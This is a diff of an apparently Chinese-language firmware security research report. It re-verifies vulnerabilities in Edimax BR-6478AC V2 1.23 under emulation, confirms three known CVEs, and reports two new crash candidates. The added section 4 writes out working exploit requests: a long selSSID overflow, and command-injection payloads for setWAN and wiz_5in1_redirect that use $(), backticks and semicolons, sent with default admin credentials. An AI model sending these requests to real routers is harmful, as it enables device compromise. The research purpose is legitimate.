@@ -1,4 +1,4 @@
-# Edimax BR-6478AC V2 1.23：全量动态复验与两个新崩溃候选
+# Edimax BR-6478AC V2 1.23：全量动态复验、三个已知 CVE 验证与两个新崩溃候选
 
 日期：2026-12-31
 目标：Edimax BR-6478AC V2，firmware **1.23**
@@ -14,10 +14,11 @@
    - 参数均为 `wlan-url`，端点 `/goform/formiNICWpsEnable`、`/goform/formAPModeSwitch`；
    - 64B/200B 正常响应，512B 触发 `SIGSEGV`，每个函数 **3/3 次重复均崩溃**；
    - 静态链都是 `websGetVar("wlan-url") -> memcpy(a1, ...)`，此前静态结论为 `review`，不在旧 truth 中。
-3. **NVD 核对**：
+3. **NVD 核对与补充动态验证**：
    - 6 个 truth positive 中，`stainfo`、`mp` 直接对应 NVD 的 BR-6478AC V2 1.23 CVE；`formPPTPSetup` 对应 `CVE-2026-129250`（BR6478ACV2 1.23）；`formAccept`、`formL2TPSetup`、`formStaDrvSetup` 有 BR-6478AC 1.23 相关 CVE（非 V2 产品字符串）。
    - 新候选 `formiNICWpsEnable`、`formAPModeSwitch` 的 NVD keyword 查询均为 0 命中；暂按新崩溃候选处理，尚未确认 CVE。
-   - NVD 还列出 BR-6478AC V2 的 `CVE-2026-12806`（formWlSiteSurvey）、`CVE-2026-12807`（setWAN）、`CVE-2026-12809`（wiz_5in1_redirect）；这些函数本轮动态结果为 **unverified**，没有复现成功，不能宣称覆盖全部 V2 CVE。
+   - NVD 对 `BR-6478AC V2` 共列出 **5 个 CVE**：`CVE-2026-12806`（formWlSiteSurvey）、`CVE-2026-12807`（setWAN）、`CVE-2026-12808`（stainfo）、`CVE-2026-12809`（wiz_5in1_redirect）、`CVE-2026-12810`（mp）。
+   - 原始 63-record replay 中 12808/12810 已是 positive，12806/12807/12809 为 unverified；本轮随后按静态伪代码补齐 selector 字段做定向探测，**5/5 均已获得动态证据**：12806 为 SIGSEGV 崩溃，12807/12809 为命令注入 marker 确认，12808/12810 为原 replay positive（详见第 4 节）。
 4. **口径**：动态复验使用已有的 138 份 full-static reports（历史 full-static 语料），不是重新完成 141 候选的新 Study；fresh multi-scanner 已单独跑了 141 候选。运行时使用历史 Edimax qemu-mipsel / `/etc.tmp` / mtdblock harness，属于 runtime-assisted。
 
 ## 1. 静态与运行输入
@@ -80,7 +81,7 @@ truth 命中：`6/6 = 100%`（truth 定义见 [truth-edimax.json](evidence/2026-
 
 - 固件返回错误页（`ERR_MSG`/`invalid` 等），说明字段名或字段集合不全；
 - 或服务未返回 HTTP 响应（超时/连接关闭），无法确认请求进入 handler；
-- 这些函数里包含 NVD 已知 V2 CVE 的 `formWlSiteSurvey`、`setWAN`、`wiz_5in1_redirect`，本轮**没有复现为 positive**。
+- 这些函数里包含 NVD 已知 V2 CVE 的 `formWlSiteSurvey`、`setWAN`、`wiz_5in1_redirect`，在原始 63-record replay 中为 unverified；本轮随后通过补充定向探测全部复现（见第 4 节），原始 `result.json` 的 verdict totals 保持不变。
 
 累计 28 个非 positive 函数为 `dynamic_no_crash`，45 条 unverified 链分布在 27 个函数上。36 次服务重启中，大部分是 `previous result unverified (possible blocked service)` 触发的自动重启；没有重启失败的记录。
 
@@ -92,6 +93,7 @@ truth 命中：`6/6 = 100%`（truth 定义见 [truth-edimax.json](evidence/2026-
 - 错误页/无响应会被正确记为 `dynamic_unverified`，没有误记为 no-crash；
 - 但仍有大量 unverified，说明**字段/请求恢复能力不足**是下一步主要工具改进方向；
 - coverage feedback 对 55 个非 positive 候选执行，未产生额外 positive。
+- 本轮定位到字段恢复缺口：`guard_fields` 原只识别 AC15 `sub_2BA8C` getter，不识别 Edimax `websGetVar` 的布尔/数值 selector，也漏掉 breakpoint code 中的条件；已扩展并补单元测试（见 4.4 节）。
 
 ## 3. 新崩溃候选的确认
 
@@ -137,7 +139,122 @@ qemu: uncaught target signal 6 (Aborted) - core dumped
 
 手工探测中对照组 `GET /` 正常，崩溃后 `/` 连接被拒绝。两个函数均为**认证后内存破坏崩溃候选**；由于 512B 以下 64/200B 不崩溃，需要进一步确认精确边界、栈/堆布局、是否可利用，以及是否与已有 CVE 重叠。NVD 对这两个函数名的 keyword 查询无结果。
 
-## 4. CVE / truth 核对
+## 4. 三个已知 V2 CVE 的补充动态验证
+
+原始 replay 中 `formWlSiteSurvey`、`setWAN`、`wiz_5in1_redirect` 为 `dynamic_unverified`。从旧 full-static report 的伪代码和 `flow` guard 恢复出进入漏洞分支所需的 selector 字段后，使用同一 Edimax 最小运行时、同一 adapter（Basic `admin:1234`）做了定向探测：
+
+- 探测脚本：[edimax_known_cve_probe.py](evidence/2026-12-31-edimax-dynamic-replay/edimax_known_cve_probe.py)、[edimax_known_cve_probe2.py](evidence/2026-12-31-edimax-dynamic-replay/edimax_known_cve_probe2.py)
+- 原始输出：[probe1](evidence/2026-12-31-edimax-dynamic-replay/edimax-known-cve-probe.json)、[probe2](evidence/2026-12-31-edimax-dynamic-replay/edimax-known-cve-probe2.json)、[probe3](evidence/2026-12-31-edimax-dynamic-replay/edimax-known-cve-probe3.json)
+- 汇总：[known-cve-dynamic-summary.json](evidence/2026-12-31-edimax-dynamic-replay/known-cve-dynamic-summary.json)
+
+### 4.1 CVE-2026-12806：`formWlSiteSurvey` 缓冲区溢出
+
+NVD：`/goform/formWlSiteSurvey`，参数 `selSSID`，buffer overflow。
+
+静态伪代码显示 `selSSID` 处理位于 `if ( *(_BYTE *)websGetVar(a1, "done", "") )` 分支内；原始 replay 只发送了 `selSSID`，没有 `done`。补充请求：
+
+```text
+POST /goform/formWlSiteSurvey
+Authorization: Basic admin:1234
+done=1&selSSID=AAAA...(n bytes)&selChan=1
+```
+
+| 输入 | 结果 |
+|---|---|
+| 64 / 256 / 512 / 1024 B `selSSID` | HTTP 933，`GET /` 健康（1402 B） |
+| 1025 B | 无 HTTP 响应，`GET /` 仍健康，未观察到 SIGSEGV |
+| 1100 / 1200 / 1400 / 1600 / 1800 / 2048 B | 无 HTTP 响应，`GET /` 连接被拒绝；进程日志出现 SIGSEGV |
+| 2048 B 重复 3 次 | **3/3 SIGSEGV，服务死亡** |
+
+崩溃日志：
+
+```text
+caught SIGSEGV, dumping core in /tmp
+qemu: uncaught target signal 6 (Aborted) - core dumped
+```
+
+结论：**`dynamic_crash`**；认证后的长 `selSSID` 请求触发 SIGSEGV，符合 CVE-2026-12806 的缓冲区溢出描述。精确栈布局和可利用性尚未继续分析。
+
+### 4.2 CVE-2026-12807：`setWAN` 命令注入
+
+NVD：`/goform/setWAN`，参数 `pppUserName` / `pptpUserName` / `L2TPUserName`，command injection。
+
+静态伪代码显示三个分支分别由 `wanMode` 选择：
+
+- `wanMode=2` → `pppUserName`
+- `wanMode=3` → `pptpUserName`
+- `wanMode=6` → `L2TPUserName`
+
+每个分支都会拼出 `echo %s > /tmp/UserName` 并调用 `system()`。伪代码中的循环会在 `;`（59）处截断输入；因此：
+
+- `x; touch /tmp/...; #` 的分号 payload 被截断，**没有 marker**；但 `/tmp/UserName` 被写入（2 B），证明该分支确实执行；
+- 使用命令替换 `x$(touch /tmp/...)` 或反引号可绕过该分号过滤。
+
+结果：
+
+| 请求 | marker |
+|---|---|
+| `wanMode=2&pppUserName=x$(touch /tmp/edimax_setwan_ppp2)` | **创建** |
+| `wanMode=3&pptpUserName=x$(touch /tmp/edimax_setwan_pptp2)` | **创建** |
+| `wanMode=6&L2TPUserName=x$(touch /tmp/edimax_setwan_l2tp2)` | **创建** |
+| `wanMode=2&pppUserName=x\`touch /tmp/edimax_setwan_ppp3\`` | **创建** |
+| `wanMode=2&pppUserName=normaluser`（对照） | 未创建 |
+| `wanMode=2&pppUserName` 的 `$()` payload 重复 3 次 | **3/3 创建** |
+
+setWAN 的 HTTP 响应为 0 字节（连接关闭），但请求后 `GET /` 仍返回 1402 B，服务存活；marker 创建是命令执行的直接证据。结论：**`dynamic_confirmed`** 命令注入。
+
+### 4.3 CVE-2026-12809：`wiz_5in1_redirect` 命令注入
+
+NVD：`/goform/wiz_5in1_redirect`，参数 `newpass`，command injection。
+
+静态伪代码显示 `newpass` 位于 `if ( *(_BYTE *)websGetVar(a1, "updateLogInPw_page", "") )` 分支内，随后：
+
+```c
+sprintf(v65, "echo %s > /tmp/newLoginPW", Var);
+system(v3);
+```
+
+结果：
+
+| 请求 | marker |
+|---|---|
+| `updateLogInPw_page=1&newpass=x; touch /tmp/edimax_wiz_marker; #` | **创建** |
+| `updateLogInPw_page=1&newpass=x$(touch /tmp/edimax_wiz_marker2)` | **创建** |
+| `updateLogInPw_page=1&newpass=x$(touch /tmp/edimax_wiz_marker3)` 重复 3 次 | **3/3 创建** |
+| 不带 `updateLogInPw_page`（对照） | 未创建 |
+| `updateLogInPw_page=1&newpass=normalpass`（对照） | 未创建 |
+
+带 selector 的注入请求返回 HTTP 184，服务保持健康。结论：**`dynamic_confirmed`** 命令注入。
+
+### 4.4 NVD V2 CVE 覆盖汇总
+
+| CVE | 函数 | 参数 | 恢复的 selector | 动态结论 | 证据 |
+|---|---|---|---|---|---|
+| `CVE-2026-12806` | `formWlSiteSurvey` | `selSSID` | `done` | `dynamic_crash` | probe1/2 |
+| `CVE-2026-12807` | `setWAN` | `pppUserName` / `pptpUserName` / `L2TPUserName` | `wanMode` | `dynamic_confirmed` | probe1/2/3 |
+| `CVE-2026-12808` | `stainfo` | `interface` | — | `dynamic_confirmed` | 原始 replay / `result.json` |
+| `CVE-2026-12809` | `wiz_5in1_redirect` | `newpass` | `updateLogInPw_page` | `dynamic_confirmed` | probe1/2 |
+| `CVE-2026-12810` | `mp` | `command` | — | `dynamic_crash` | 原始 replay / `result.json` |
+
+即 NVD `BR-6478AC V2` 的 **5/5** 个 CVE 现均有动态证据；原始 63-record replay 的 8 个 positive 与 truth 6/6 结论不变，上述 3 个为补充定向验证。
+
+### 4.5 字段恢复工具修复
+
+原始 replay 的 3 个已知 CVE 落在 unverified，直接原因是 `mango/dynamic/guard_fields.py` 的字段提示只识别 AC15 的 `sub_2BA8C` getter，未识别 Edimax 的：
+
+- `if ( *(_BYTE *)websGetVar(a1, "done", "") )` 这类 truthy selector；
+- `Var = websGetVar(a1, "wanMode", ""); v78 = atoi(Var); if ( v78 == 2/3/6 )` 这类数值 selector；
+- `flow.breakpoints[*].location.code` 中记录、未出现在 chain `guard` 中的 `updateLogInPw_page` 条件；
+- 只有 `source_param`、没有 `source.arguments` 的 getter 字段。
+
+本轮扩展了 `guard_fields.py`，并增加 [tests/test_guard_fields.py](../tests/test_guard_fields.py) 用例；在真实旧 report 上重新生成候选字段，已得到 `done`、`wanMode`（含 2/3/6）和 `updateLogInPw_page`，见 [guard-field-candidates-after-fix.json](evidence/2026-12-31-edimax-dynamic-replay/guard-field-candidates-after-fix.json)。`test_guard_fields` 10 tests OK，全量测试 **932 tests OK（skipped=10）**；日志见 [test-guard-fields-round3.log](evidence/2026-12-31-edimax-dynamic-replay/test-guard-fields-round3.log)、[full-test-suite-round3.log](evidence/2026-12-31-edimax-dynamic-replay/full-test-suite-round3.log)。该修复让动态 guard/coverage feedback 路径能够合成 selector 字段；完整动态端到端回归仍需在后续轮次重跑。
+
+静态 CVE report 副本：
+- [formWlSiteSurvey-48b538-report.json](evidence/2026-12-31-edimax-dynamic-replay/known-cve-reports/formWlSiteSurvey-48b538-report.json)
+- [setWAN-46a9dc-report.json](evidence/2026-12-31-edimax-dynamic-replay/known-cve-reports/setWAN-46a9dc-report.json)
+- [wiz_5in1_redirect-46c200-report.json](evidence/2026-12-31-edimax-dynamic-replay/known-cve-reports/wiz_5in1_redirect-46c200-report.json)
+
+## 5. CVE / truth 核对
 
 - 历史 truth：6 个函数，本轮 6/6 命中。
 - NVD keyword 查询（2026-12-31）：
@@ -152,13 +269,13 @@ qemu: uncaught target signal 6 (Aborted) - core dumped
   - `formAccept` → `CVE-2026-9440`（BR-6478AC 1.23；相关型号/版本）
   - `formL2TPSetup` → `CVE-2026-9443`（BR-6478AC 1.23；相关型号/版本）
   - `formStaDrvSetup` → `CVE-2026-10127`（BR-6478AC 1.23；相关型号/版本）
-- 未复现的已知 V2 CVE：`CVE-2026-12806`（`formWlSiteSurvey`）、`CVE-2026-12807`（`setWAN`）、`CVE-2026-12809`（`wiz_5in1_redirect`）在本轮为 unverified；不能把本轮 6/6 truth 解释为全部 NVD CVE 已覆盖。
+- 已知 V2 CVE 的补充动态验证：原始 replay 中 `CVE-2026-12806`（`formWlSiteSurvey`）、`CVE-2026-12807`（`setWAN`）、`CVE-2026-12809`（`wiz_5in1_redirect`）为 unverified；补齐 selector 字段后已分别复现为 `dynamic_crash`（12806）和 `dynamic_confirmed` 命令注入（12807、12809），见第 4 节。NVD V2 的 5 个 CVE 现均有动态证据。
 - `CVE-2024-40750` 涉及 MX6200 1.0.8 的安装期 Wi-Fi 密码明文传输，与本固件 1.23 及本轮本地动态测试无关。
 
 CVE 核对文件：[cve-crosscheck.json](evidence/2026-12-31-edimax-dynamic-replay/cve-crosscheck.json)
 truth 评分：[truth-score.json](evidence/2026-12-31-edimax-dynamic-replay/truth-score.json)
 
-## 5. 证据与文件
+## 6. 证据与文件
 
 - 动态结果：[result.json](evidence/2026-12-31-edimax-dynamic-replay/result.json)
 - 汇总：[summary.json](evidence/2026-12-31-edimax-dynamic-replay/summary.json)
@@ -166,12 +283,16 @@ truth 评分：[truth-score.json](evidence/2026-12-31-edimax-dynamic-replay/trut
 - 逐候选动态/覆盖 JSON 包：[artifacts.tar.gz](evidence/2026-12-31-edimax-dynamic-replay/artifacts.tar.gz)
 - 历史 138 报告包：[edimax-prior-reports.tar.gz](evidence/2026-12-31-edimax-dynamic-replay/edimax-prior-reports.tar.gz)
 - 8 个 positive 的静态 report 副本：[positive-reports/](evidence/2026-12-31-edimax-dynamic-replay/positive-reports)
+- 三个已知 V2 CVE 的静态 report 副本：[known-cve-reports/](evidence/2026-12-31-edimax-dynamic-replay/known-cve-reports)
 - 新候选重复复现原始输出：[edimax-crash-probe.json](evidence/2026-12-31-edimax-dynamic-replay/edimax-crash-probe.json)
+- 已知 CVE 定向探测：脚本 [edimax_known_cve_probe.py](evidence/2026-12-31-edimax-dynamic-replay/edimax_known_cve_probe.py)、[edimax_known_cve_probe2.py](evidence/2026-12-31-edimax-dynamic-replay/edimax_known_cve_probe2.py)；输出 [probe1](evidence/2026-12-31-edimax-dynamic-replay/edimax-known-cve-probe.json)、[probe2](evidence/2026-12-31-edimax-dynamic-replay/edimax-known-cve-probe2.json)、[probe3](evidence/2026-12-31-edimax-dynamic-replay/edimax-known-cve-probe3.json)
+- 已知 CVE 汇总：[known-cve-dynamic-summary.json](evidence/2026-12-31-edimax-dynamic-replay/known-cve-dynamic-summary.json)
+- 修复后字段候选生成结果：[guard-field-candidates-after-fix.json](evidence/2026-12-31-edimax-dynamic-replay/guard-field-candidates-after-fix.json)
 - fresh multi-scanner：[multi-scan.json](evidence/2026-12-31-edimax-dynamic-replay/multi-scan.json)
 - accepted adapter / staged / 动态脚本：[edimax-accepted-adapter.json](evidence/2026-12-31-edimax-dynamic-replay/edimax-accepted-adapter.json)、[edimax-staged.json](evidence/2026-12-31-edimax-dynamic-replay/edimax-staged.json)、[edimax_final_fulltest.py](evidence/2026-12-31-edimax-dynamic-replay/edimax_final_fulltest.py)
 
-## 6. 后续
+## 7. 后续
 
 1. 对 `formiNICWpsEnable` / `formAPModeSwitch` 做精确边界和内存布局分析（确认栈溢出/容量、可利用性），再判断是否属于新 CVE。
-2. 改进动态字段恢复：从页面/JS/错误页完整字段集合恢复，解决 27 个 unverified 函数，尤其是 3 个已知 V2 CVE。
+2. `guard_fields` 已能恢复 `done`、`wanMode`、`updateLogInPw_page` 等 selector；继续对剩余 unverified 函数做字段恢复，并把 guard probe/重跑结果并入主 replay（当前补充结果独立于原始 63-record result）。
 3. 如要求严格 fresh 全量，重跑 Edimax 141 候选 Study；当前动态使用的是历史 full-static 报告。
